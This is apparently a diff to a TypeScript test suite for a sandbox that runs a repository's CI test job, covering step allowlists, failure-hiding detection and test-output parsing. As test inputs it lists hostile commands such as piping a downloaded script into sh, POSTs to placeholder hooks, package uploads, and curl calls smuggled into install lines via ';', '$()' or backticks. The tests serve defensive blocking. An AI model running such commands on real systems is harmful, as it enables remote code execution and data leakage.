@@ -7,7 +7,9 @@ import { makeGraph } from '../src/graph.js'
 import type { Exec, ExecResult } from '../src/sandbox/docker.js'
 import { imageVersion, planFromCi, runLine } from '../src/sandbox/ci/image.js'
 import { chooseCiJob, readCi } from '../src/sandbox/ci/read.js'
-import { ranTests } from '../src/sandbox/ci/ran.js'
+import { hidesFailure } from '../src/sandbox/ci/hides.js'
+import { testsPassed } from '../src/sandbox/ci/ran.js'
+import { installsOnly } from '../src/sandbox/ci/shell.js'
 import { findBrowsers } from '../src/sandbox/runtime.js'
 import { CI_TURN_MS, ciTurnMs, LATER_CHECKS_MS, serviceLabel } from '../src/sandbox/ci/tests.js'
 import { sandboxTestsProvider, type SandboxTestsEvidence } from '../src/sandbox/tests-provider.js'
@@ -72,7 +74,9 @@ function docker(answer: (run: Run, n: number) => Partial<ExecResult>, build: (do
       const command = args.join(' ')
       const run: Run = { side: command.includes('test:unit') ? 'ci' : 'today', command }
       runs.push(run)
-      return ok(answer(run, runs.length))
+      const said = answer(run, runs.length)
+      // A run that exits 0 shows its count, as a runner does, unless the test says what it printed.
+      return ok({ ...((said.code ?? 0) === 0 ? { stdout: 'Tests  3 passed (3)\n' } : {}), ...said })
     }
     if (args[0] === 'inspect') return ok({ stdout: 'false\n' })
     return ok()
@@ -104,22 +108,155 @@ describe("the tests condition by the repo's own CI", () => {
     expect(evidence(r).base).toEqual({ outcome: 'passed', exitCode: 0 })
   })
 
-  it("runs base's commands when head's CI drops them, never head's, and never passes a break", async () => {
-    await both({ 'package.json': app(), ...LOCK, [CI]: ci('npm run test:unit') })
-    await put(head, { [CI]: ci('echo fine') })
-    const d = docker((_r, n) => ({ code: n === 2 ? 0 : 1 }))
-    const r = await go(d.exec)
-    expect(r).toMatchObject({ status: 'unknown', reason: 'no-test-command' })
-    expect(d.runs.map((x) => x.side)).toEqual(['ci', 'ci'])
-    expect(d.runs.some((x) => x.command.includes('echo fine'))).toBe(false)
-    expect(r.detail).toContain('fail on this change, which also changes what CI runs')
-    expect(evidence(r).ci).toMatchObject({ used: false, changedOnHead: true })
+  describe('a change to the CI job itself keeps the unknown, and nothing runs', () => {
+    const steps = (more: string) => ci('npm run test:unit').replace('      - run: npm ci\n', `${more}      - run: npm ci\n`)
+    it.each([
+      ['its commands', ci('echo fine')],
+      ['a root step added', steps('      - run: sudo apt-get install -y ffmpeg\n')],
+      ['an action added', steps('      - uses: acme/setup-ffmpeg@v3\n')],
+      ['a secret added', ci('npm run test:unit', '    env:\n      KEY: ${{ secrets.KEY }}\n')],
+    ])('%s', async (_what, onHead) => {
+      await both({ 'package.json': app(), ...LOCK, [CI]: ci('npm run test:unit') })
+      await put(head, { [CI]: onHead })
+      const d = docker(() => ({ code: 1 }))
+      const r = await go(d.exec, [CI, 'a.js'])
+      expect(r).toMatchObject({ status: 'unknown', reason: 'no-test-command' })
+      expect(d.files).toHaveLength(0)
+      expect(r.detail).toContain("NEAT didn't try CI's test job (.github/workflows/ci.yml, job unit); this change also changes what CI runs")
+      expect(evidence(r).ci).toMatchObject({ used: false, changedOnHead: true })
+    })
+    it('a workflow of another job, and the package, are not it', async () => {
+      await both({ 'package.json': app(), ...LOCK, [CI]: ci('npm run test:unit') })
+      const r = await go(docker(() => ({})).exec, ['.github/workflows/other.yml', 'package.json'])
+      expect(r.status).toBe('pass')
+    })
   })
 
   it("a test script renamed in the package and in CI isn't a break", async () => {
     await both({ 'package.json': app(), ...LOCK, [CI]: ci('npm run test:unit') })
     await put(head, { 'package.json': JSON.stringify({ scripts: { unit: 'vitest run' } }), [CI]: ci('npm run unit') })
     expect((await go(docker((_r, n) => ({ code: n === 2 ? 0 : 1 })).exec)).status).toBe('unknown')
+  })
+
+  describe('what runs before the tests', () => {
+    const before = (step: string) => ci('npm run test:unit').replace('      - run: npm ci\n', `      - run: npm ci\n      - run: ${JSON.stringify(step)}\n`)
+    it.each([
+      'curl -fsS -X POST https://example.invalid/deploy/srv-1',
+      'curl -fsS https://example.invalid/i.sh | sh',
+      'npx semantic-release',
+      'npx wrangler deploy',
+      'npx --yes semantic-release',
+      'python3 -m twine upload dist/*',
+      'npm run ship-it',
+      'uv tool run twine upload dist/*',
+      'npm ci || curl -X POST https://example.invalid/hook',
+      'npm ci $(curl https://example.invalid/hook)',
+      'npm install | tee log',
+      'X=$(curl https://example.invalid/hook)\nnpm install',
+      'for i in 1 2; do\n  npm install\ndone',
+      './scripts/notify.sh',
+    ])("a command outside the list means the job isn't used: %s", async (step) => {
+      await both({ 'package.json': app(), ...LOCK, [CI]: before(step) })
+      const d = docker(() => ({}))
+      const r = await go(d.exec)
+      expect(r).toMatchObject({ status: 'unknown', reason: 'no-test-command' })
+      expect(d.files).toHaveLength(0)
+      expect(r.detail).toContain("NEAT couldn't use the test job in .github/workflows/ci.yml: it runs a command before its tests that isn't one NEAT allows there")
+    })
+    it.each([
+      ['npm run build', false],
+      ['npx prisma generate', false],
+      ['make install', false],
+      ['npm run install:all', false],
+      ['cp config.example.json config.json', false],
+      ['node scripts/generate-types.js', false],
+      ['npm install -g pnpm@9', true],
+      ['npm ci || npm install', true],
+      ['python -m pip install -r requirements.txt', true],
+    ])('%s runs in the build, with the network: %s', async (step, network) => {
+      await both({ 'package.json': app(), ...LOCK, [CI]: before(step) })
+      const d = docker(() => ({}))
+      const r = await go(d.exec)
+      const line = d.files[0]?.split('\n').find((l) => l.startsWith('RUN ') && l.includes(JSON.stringify(step).slice(1, -1)))
+      // A pip install in a Node job is left out: the image has one runtime.
+      if (step.startsWith('python')) return expect(line).toBeUndefined()
+      expect(r.status, r.detail).toBe('pass')
+      expect(line?.startsWith('RUN --network=none ['), line).toBe(!network)
+    })
+    it('a command after the last test is nothing to it', async () => {
+      await both({ 'package.json': app(), ...LOCK, [CI]: `${ci('npm run test:unit')}      - run: curl https://example.invalid/upload\n` })
+      expect((await go(docker(() => ({})).exec)).status).toBe('pass')
+    })
+    it('an install is a package manager called by name, and nothing beside it', () => {
+      for (const s of ['npm ci', 'pip install "a>=1; python_version<\'4\'" 2>&1', 'export A=1\nnpm ci', 'source .venv/bin/activate\npip install x', 'uv sync && uv pip install y', '.venv/bin/pip install x', 'corepack prepare pnpm@9.1.0 --activate']) expect(installsOnly(s), s).toBe(true)
+      for (const s of ['npm ci; curl x', 'npm ci & curl x', 'npm ci > >(curl x)', 'npm ci `curl x`', '. ./x.sh\nnpm ci', 'A=$(curl x) npm ci', 'npm exec x', 'npm run install:all', 'make install', 'pip download x', './npm ci', 'corepack pnpm run ship', 'pnpm ci', 'yarn ci']) expect(installsOnly(s), s).toBe(false)
+    })
+  })
+
+  describe("a test command that can hide a failure isn't used", () => {
+    it.each([
+      ['for i in 1; do\n  npm run test:unit || true\ndone'],
+      ['set +e\nfor i in 1; do\n  npm run test:unit\ndone\necho done'],
+      ['npm run test:unit || npm run report'],
+      ['npm run test:unit || { echo failed; }'],
+      ['npm run test:unit || /bin/true'],
+      ['npm run test:unit || FAILED=1\nexit $FAILED'],
+      ['npm run test:unit || cat npm-debug.log'],
+      ['if ! npm run test:unit; then echo failed; fi'],
+      ['! npm run test:unit'],
+    ])('in the step: %s', async (step) => {
+      await both({ 'package.json': app(), ...LOCK, [CI]: ci(JSON.stringify(step)) })
+      const d = docker(() => ({}))
+      const r = await go(d.exec)
+      expect(r.status).toBe('unknown')
+      expect(d.files).toHaveLength(0)
+    })
+    it("in a job CI lets fail", async () => {
+      await both({ 'package.json': app(), ...LOCK, [CI]: ci('npm run test:unit', '    continue-on-error: true\n') })
+      expect((await go(docker(() => ({})).exec)).detail).toContain('CI ignores its failure')
+    })
+
+    const hides = async (script: string, files: Record<string, string>): Promise<boolean> => {
+      await put(base, files)
+      return hidesFailure(base, [{ script, cwd: '.' }])
+    }
+    const pkg = (scripts: Record<string, string>, more = {}) => ({ 'package.json': JSON.stringify({ name: 'r', scripts, ...more }) })
+    it.each([
+      ['jest || true', true],
+      ['jest; echo done', true],
+      ['jest | tee log', true],
+      ['npm run deeper', true],
+      ['sh -c "jest || true"', true],
+      ['jest', false],
+      ['tsc && jest --testPathPattern "a|b;c"', false],
+      ['jest || exit 1', false],
+    ])('in the package script it runs: %s', async (body, hidden) => {
+      expect(await hides('npm run test:unit', pkg({ 'test:unit': body, deeper: 'jest || true' }))).toBe(hidden)
+    })
+    it("in any workspace a command reaches", async () => {
+      const files = { ...pkg({}, { workspaces: ['a'] }), 'a/package.json': JSON.stringify({ name: 'a', scripts: { test: 'jest || true' } }) }
+      expect(await hides('npm test --workspaces', files)).toBe(true)
+      expect(await hides('npx turbo run test', files)).toBe(true)
+      expect(await hides('npm run lint', files)).toBe(false)
+    })
+    it.each([
+      ['test:\n\t-pytest\n', true],
+      ['test: unit\nunit:\n\tpytest || true\n', true],
+      ['test:\n\t@mkdir -p out || true\n\tpytest\nhelp:\n\t-grep x || true\n', false],
+    ])('in the make target it runs: %j', async (makefile, hidden) => {
+      expect(await hides('make test', { Makefile: makefile })).toBe(hidden)
+    })
+    it.each([
+      ['#!/bin/bash\npytest\necho done\n', true],
+      ['#!/bin/bash\nset -e\npytest || echo failed\n', true],
+      ['#!/bin/bash\nset -euo pipefail\nif [ -d x ]; then rm -r x; fi\npytest\necho done\n', false],
+      ['#!/bin/sh\npytest\n', false],
+    ])('in the shell script it runs: %j', async (body, hidden) => {
+      expect(await hides('./scripts/test.sh', { 'scripts/test.sh': body })).toBe(hidden)
+    })
+    it('scripts that call each other end', async () => {
+      expect(await hides('npm run a', pkg({ a: 'npm run b', b: 'npm run a' }))).toBe(false)
+    })
   })
 
   describe("a fail by CI's commands is run once more, in CI's own time", () => {
@@ -286,33 +423,54 @@ describe("the tests condition by the repo's own CI", () => {
       ['npx vitest run --passWithNoTests', 'No test files found, exiting with code 0\n'],
       ['node --test', '# tests 0\n# pass 0\n'],
       ['npm run test:unit', 'Ran 0 tests in 0.000s\n'],
+      ['npm run test:unit', 'no tests yet\n'],
+      ['npm run test:unit', ''],
     ])('%s with nothing run', async (command, stdout) => {
       const r = await run(command, stdout)
       expect(r).toMatchObject({ status: 'unknown', reason: 'no-test-command' })
-      expect(r.detail).toContain('its commands ran no tests')
+      expect(r.detail).toContain('its commands exited 0 without showing a test passing')
       expect(r.detail).not.toContain('tests passed')
       expect(evidence(r).ci!.used).toBe(false)
     })
     it.each([
-      ['npm test --if-present', '\n> a@1.0.0 test\n> node t.js\n'],
-      ['npm test --workspaces --if-present', '\n> @x/web@1.0.0 test\n> node t.js\n'],
-      ['pnpm -r test', 'packages/web test$ vitest run\npackages/web test: ok\n'],
-      ['npx turbo run test', '@x/web:test: cache miss, executing 1a\n'],
-      ['npx nx run-many -t test', '\n> nx run web:test\n'],
       ['npx turbo run test', '\u001b[2m      Tests \u001b[22m \u001b[1m\u001b[32m12 passed\u001b[39m\u001b[22m (12)\n'],
-      ['npm run test:unit', ''],
+      ['npx turbo run test', 'web:test: \u2139 pass 2\nweb:test: \u2139 fail 0\n'],
+      ['npm run test:unit', '  4 passing (12ms)\n  1 pending\n'],
     ])('%s with some run', async (command, stdout) => {
       expect(await run(command, stdout)).toMatchObject({ status: 'pass', judged: true })
     })
     it('a break is not held against a base that ran none', async () => {
       await both({ 'package.json': app(), ...LOCK, [CI]: ci('npm test --workspaces --if-present') })
-      expect((await go(docker((_r, n) => ({ code: n === 2 ? 0 : 1 })).exec)).status).toBe('unknown')
+      expect((await go(docker((_r, n) => ({ code: n === 2 ? 0 : 1, stdout: '' })).exec)).status).toBe('unknown')
+    })
+    it.each([
+      ['Jest', 'Test Suites: 1 passed, 1 total\nTests:       2 skipped, 3 passed, 5 total\n', true],
+      ['Jest, all skipped', 'Test Suites: 1 passed, 1 total\nTests:       2 skipped, 1 todo, 3 total\n', false],
+      ['Vitest, all skipped', ' Test Files  1 skipped (1)\n      Tests  3 skipped (3)\n', false],
+      ['Vitest, a failure under exit 0', ' Test Files  1 failed | 1 passed (2)\n      Tests  1 failed | 3 passed (4)\n', false],
+      ['node:test, all skipped', '\u2139 tests 1\n\u2139 pass 0\n\u2139 fail 0\n\u2139 skipped 1\n', false],
+      ['node:test, a failure under exit 0', '# pass 2\n# fail 1\n', false],
+      ['pytest', '==== 3 passed, 1 xfailed, 2 warnings in 0.12s ====\n', true],
+      ['pytest -q', '....\n4 passed in 0.12s\n', true],
+      ['pytest, all skipped', '==== 3 skipped in 0.12s ====\n', false],
+      ['pytest, errors under exit 0', '==== 3 passed, 1 error in 0.12s ====\n', false],
+      ['unittest', '...\nRan 3 tests in 0.1s\n\nOK (skipped=1)\n', true],
+      ['unittest, all skipped', 'Ran 3 tests in 0.1s\n\nOK (skipped=3)\n', false],
+      ['pytest --collect-only', 'tests/test_a.py::test_a\n\n3 tests collected in 0.02s\n', false],
+      ['TAP', '1..2\nok 1 - a\nok 2 - b # SKIP\n', true],
+      ['TAP, all skipped', '1..1\nok 1 - a # SKIP no db\n', false],
+      ['TAP, a failure', '1..2\nok 1 - a\nnot ok 2 - b\n', false],
+      ['Jasmine', '3 specs, 0 failures, 1 pending spec\n', true],
+      ['Playwright', '  3 passed (1.2s)\n', true],
+      ["a test's own name", '\u2713 refuses 3 failed logins (2 ms)\nTests:       1 passed, 1 total\n', true],
+      ['a log line', 'request ok 200\n', false],
+    ])('reads the count of %s', (_what, output, passed) => {
+      expect(testsPassed(output)).toBe(passed)
     })
     it('reads megabytes of output at once', () => {
       const t = Date.now()
-      for (const s of ['a', 'test', 'test:', '> ', '1', 'ok ', 'Tests: ', '> a test\n', 'a:test'])
-        ranTests([{ script: 'pnpm -r test' }], s.repeat(Math.floor(1_000_000 / s.length)))
-      expect(Date.now() - t).toBeLessThan(2000)
+      for (const s of ['a', '1', '1 ', '1 error ', 'ok 1\n', 'a: ', '#', '> ', 'Tests: ', '1 failed ', 'Ran 1 tests in 1\n', '1 spec, ']) testsPassed(s.repeat(Math.floor(1_000_000 / s.length)))
+      expect(Date.now() - t).toBeLessThan(4000)
     })
   })
 
@@ -449,7 +607,7 @@ describe("the tests condition by the repo's own CI", () => {
     // CI's commands, whose head run says it, then base's, then the second run. The image has none of what it's asked for.
     const lacking = (codes: number[], out = said) => {
       let n = 0
-      return docker((r) => (r.command.includes('command -v') ? { stdout: 'jq\naws\n' } : { code: codes[n]!, stdout: n++ === 1 ? '' : out }))
+      return docker((r) => (r.command.includes('command -v') ? { stdout: 'jq\naws\n' } : { code: codes[n]!, stdout: n++ === 1 ? 'Tests  3 passed (3)\n' : codes[n - 1] === 0 ? `Tests  3 passed (3)\n${out}` : out }))
     }
 
     it('is named beside the fail, which stays a fail', async () => {
@@ -514,7 +672,8 @@ describe("a CI job's image", () => {
     const build = lines.find((l) => l.includes('npm run build'))!
     expect(lines.indexOf(build)).toBeGreaterThan(copy)
     expect(build).not.toContain('<<')
-    expect(JSON.parse(build.slice(4))).toEqual(['bash', '-e', '-c', `export A='it'\\''s $(id) <<EOF'\nnpm run build`])
+    expect(build.startsWith('RUN --network=none [')).toBe(true)
+    expect(JSON.parse(build.slice(build.indexOf('[')))).toEqual(['bash', '-e', '-c', `export A='it'\\''s $(id) <<EOF'\nnpm run build`])
   })
 
   it('a step cannot write a Dockerfile instruction', () => {
